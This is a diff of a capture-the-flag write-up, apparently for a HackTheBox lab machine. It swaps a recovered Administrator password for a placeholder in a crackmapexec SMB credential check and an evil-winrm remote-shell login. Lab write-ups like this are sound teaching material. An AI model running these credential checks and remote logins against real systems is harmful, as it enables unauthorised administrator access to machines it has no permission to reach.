@@ -50,13 +50,13 @@ print(decipher.decrypt(ciphertext).decode())
 ## Validate Access
 
 ```bash
-crackmapexec smb 10.10.10.180 -u 'Administrator' -p '!R3m0te!'
+crackmapexec smb 10.10.10.180 -u 'Administrator' -p '<recovered_password>'
 ```
 
 <figure><img src="../../.gitbook/assets/image (1259).png" alt="SMB credential validation with CrackMapExec"><figcaption></figcaption></figure>
 
 ```bash
-evil-winrm -i 10.10.10.180 -u 'Administrator' -p '!R3m0te!'
+evil-winrm -i 10.10.10.180 -u 'Administrator' -p '<recovered_password>'
 ```
 
 <figure><img src="../../.gitbook/assets/image (1260).png" alt="Evil-WinRM login with recovered TeamViewer password"><figcaption></figcaption></figure>
